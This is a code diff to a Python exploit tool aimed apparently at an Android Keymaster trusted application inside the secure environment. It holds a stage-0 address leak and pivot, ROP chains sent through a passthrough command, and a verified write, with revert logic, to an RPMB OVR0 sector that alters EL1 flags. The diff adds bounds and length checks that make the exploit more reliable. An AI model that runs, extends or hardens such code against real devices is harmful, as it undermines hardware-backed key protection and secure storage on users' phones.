@@ -24,8 +24,10 @@ _KM_SEGS = None
 
 
 def init_tw(tw_dir):
-    """Point the bundled tw/ modules at their data directory."""
-    global _TW_DIR
+    global _TW_DIR, _KM_IMG, _KM_SEGS
+    if _TW_DIR != tw_dir:
+        _KM_IMG = None
+        _KM_SEGS = None
     _TW_DIR = tw_dir
     os.environ['Q3_TW_DIR'] = tw_dir
     if tw_dir not in sys.path:
@@ -91,6 +93,9 @@ class TcpIkm:
         self.s.sendall(struct.pack('<IIII', cmd_id, len(body), rsp_size, rsp_size) + body)
         oh = self._r_exact(16)
         sr, st, bl, rsz = struct.unpack('<IIII', oh)
+        max_rsz = max(rsp_size, 0x100000)
+        if rsz > max_rsz:
+            raise RuntimeError('cc_passthrough returned implausible response size %#x (max %#x)' % (rsz, max_rsz))
         rsp = self._r_exact(rsz)
         return sr, st, bl, rsp
 
@@ -227,20 +232,21 @@ def do_stage0(tcp, log=print):
         if sr != 0:
             raise RuntimeError('stage-0 probe aborted at idx=%d (P0=%#x): sr=%#x st=%#x'
                                % (idx, p0_c, sr & 0xffffffff, st))
-        chunk = rsp[0x400:0x500]
-        if chunk != b'\x00' * 0x100:
-            fn = struct.unpack_from('<Q', chunk, 0x20)[0]
-            d0g = struct.unpack_from('<Q', chunk, 0x30)[0]
-            d1g = struct.unpack_from('<Q', chunk, 0x40)[0]
-            if (fn & 0xfff) == 0xb9c and d0g == p0_c:
-                km_base = fn - 0x2b9c
-                hit = {'P0': p0_c, 'P1': d1g, 'km_base': km_base,
-                       'cm_base': cm_base, 'srv': srv}
-                if not health(tcp):
-                    raise RuntimeError('keymaster unhealthy after stage-0 pivot')
-                log('[+] stage-0 pivot confirmed: km_base=%#x P0=%#x P1=%#x (probe #%d, %.1fs)'
-                    % (km_base, p0_c, d1g, idx + 1, time.time() - t0))
-                return hit
+        if len(rsp) >= 0x500:
+            chunk = rsp[0x400:0x500]
+            if chunk != b'\x00' * 0x100:
+                fn = struct.unpack_from('<Q', chunk, 0x20)[0]
+                d0g = struct.unpack_from('<Q', chunk, 0x30)[0]
+                d1g = struct.unpack_from('<Q', chunk, 0x40)[0]
+                if (fn & 0xfff) == 0xb9c and d0g == p0_c:
+                    km_base = fn - 0x2b9c
+                    hit = {'P0': p0_c, 'P1': d1g, 'km_base': km_base,
+                           'cm_base': cm_base, 'srv': srv}
+                    if not health(tcp):
+                        raise RuntimeError('keymaster unhealthy after stage-0 pivot')
+                    log('[+] stage-0 pivot confirmed: km_base=%#x P0=%#x P1=%#x (probe #%d, %.1fs)'
+                        % (km_base, p0_c, d1g, idx + 1, time.time() - t0))
+                    return hit
         if idx > 0 and idx % 200 == 0:
             log('    ... probed %d/%d candidates (%.1fs)' % (idx, len(dlist), time.time() - t0))
     raise RuntimeError('stage-0 pivot failed: no candidate matched (%.1fs)' % (time.time() - t0))
@@ -276,6 +282,9 @@ def perform_ovr_write(tcp, hit, kind, dump_fn, log=print):
     sr, st, _, rsp_r = tcp.raw_req(0x2109, bytes(inb_r[4:]), OVR_RSP_SZ)
     if sr != 0:
         raise RuntimeError('OVR read-only ROP failed: sr=%#x st=%#x' % (sr, st))
+    if len(rsp_r) < 0x2400:
+        raise RuntimeError('OVR read-only ROP returned truncated response (%d bytes, need >= %d)'
+                           % (len(rsp_r), 0x2400))
     code_acbc = rsp_r[0x40:0x50]
     code_ad54 = rsp_r[0x50:0x60]
     acbc_ok = code_acbc == km_file_va(0x1acbc, 16)
@@ -345,45 +354,50 @@ def perform_ovr_write(tcp, hit, kind, dump_fn, log=print):
         % (kind, sector0_orig[8], target))
     srw, stw, _, rsp_w = tcp.raw_req(0x2109, bytes(inb_w[4:]), OVR_RSP_SZ)
 
-    w0_wr = struct.unpack_from('<I', rsp_w, 0x30)[0]
-    w0_rb = struct.unpack_from('<I', rsp_w, 0x38)[0]
-    rb_w = rsp_w[0x400:0x2400]
-    rop_diffs = [i for i in range(0x2000) if rb_w[i] != btmk_pre_rop[i]]
-    srv_after_ok = (rsp_w[0x80:0xe0] == srv_hdr)
+    rsp_w_ok = len(rsp_w) >= 0x2400
+    w0_wr = struct.unpack_from('<I', rsp_w, 0x30)[0] if len(rsp_w) >= 0x34 else 0xffffffff
+    w0_rb = struct.unpack_from('<I', rsp_w, 0x38)[0] if len(rsp_w) >= 0x3c else 0xffffffff
+    rb_w = rsp_w[0x400:0x2400] if rsp_w_ok else b''
+    rop_diffs = [i for i in range(0x2000) if rb_w[i] != btmk_pre_rop[i]] if rsp_w_ok else []
+    srv_after_ok = (len(rsp_w) >= 0xe0 and rsp_w[0x80:0xe0] == srv_hdr)
 
     h_after = health(tcp)
     rpmb_post = dump_fn()
     el1_slice = rpmb_post[0x1800:0x3800]
     el1_diffs = [i for i in range(0x2000) if el1_slice[i] != rpmb_pre[0x1800 + i]]
-    el1_matches_rb = (el1_slice == rb_w)
+    el1_matches_rb = (rsp_w_ok and el1_slice == rb_w)
     el1_flags_post = struct.unpack_from('<I', rpmb_post, 0x1808)[0]
 
-    ok_write = (srw == 0 and w0_wr == 0 and w0_rb == 0 and h_after and
+    ok_write = (srw == 0 and rsp_w_ok and w0_wr == 0 and w0_rb == 0 and h_after and
                 rop_diffs == [8] and rb_w[8] == target and
                 el1_diffs == [8] and el1_flags_post == target and
                 el1_matches_rb and srv_after_ok)
-    log('    write result: sr=%#x st=%#x w0_wr=%#x w0_rb=%#x rop_diffs=%s el1_diffs=%s '
+    log('    write result: sr=%#x st=%#x rsz=%d w0_wr=%#x w0_rb=%#x rop_diffs=%s el1_diffs=%s '
         'el1==rop:%s srv_ok:%s health:%s el1_flags=%#x'
-        % (srw, stw, w0_wr, w0_rb, rop_diffs[:8], el1_diffs[:8],
+        % (srw, stw, len(rsp_w), w0_wr, w0_rb, rop_diffs[:8], el1_diffs[:8],
            el1_matches_rb, srv_after_ok, h_after, el1_flags_post))
 
     if not ok_write:
-        if h_after:
+        if not el1_diffs:
+            log('[!] write verification failed, but EL1 RPMB dump is unchanged - skipping revert write.')
+        elif h_after:
             log('[!] write verification failed - keymaster is healthy, reverting OVR0 sector to pre-write bytes...')
             try:
+                rev_info = get_leak(tcp, expect=hit)
                 kb3 = fresh_kb(tcp)
-                inb_rev, _ = build_ovr_inb('write', kb3, p0, p1, srv, km_base, cm_base, s_after,
-                                           q_leak=q_leak, sector_new=sector0_orig,
-                                           sector_orig=sector0_orig, exit_mode='mink')
+                inb_rev, _ = build_ovr_inb('write', kb3, p0, p1, srv, km_base, cm_base,
+                                           rev_info['S_after'], q_leak=rev_info['q_leak'],
+                                           sector_new=sector0_orig, sector_orig=sector0_orig,
+                                           exit_mode='mink')
                 srr, _, _, rsp_rev = tcp.raw_req(0x2109, bytes(inb_rev[4:]), OVR_RSP_SZ)
-                w0_rev = struct.unpack_from('<I', rsp_rev, 0x30)[0]
-                rb_rev = rsp_rev[0x400:0x2400]
+                w0_rev = struct.unpack_from('<I', rsp_rev, 0x30)[0] if len(rsp_rev) >= 0x34 else 0xffffffff
+                rb_rev = rsp_rev[0x400:0x2400] if len(rsp_rev) >= 0x2400 else b''
                 h_rev = health(tcp)
                 rpmb_rev = dump_fn()
                 rev_el1_ok = (rpmb_rev[0x1800:0x3800] == rpmb_pre[0x1800:0x3800])
-                rev_rop_ok = (rb_rev == btmk_pre_rop)
-                log('    revert: sr=%#x w0=%#x rop_restored=%s el1_restored=%s health=%s'
-                    % (srr, w0_rev, rev_rop_ok, rev_el1_ok, h_rev))
+                rev_rop_ok = (len(rb_rev) == 0x2000 and rb_rev == btmk_pre_rop)
+                log('    revert: sr=%#x rsz=%d w0=%#x rop_restored=%s el1_restored=%s health=%s'
+                    % (srr, len(rsp_rev), w0_rev, rev_rop_ok, rev_el1_ok, h_rev))
             except Exception as e:
                 log('[!] revert attempt raised: %s' % e)
         raise RuntimeError('RPMB OVR0 %s write failed verification' % kind)
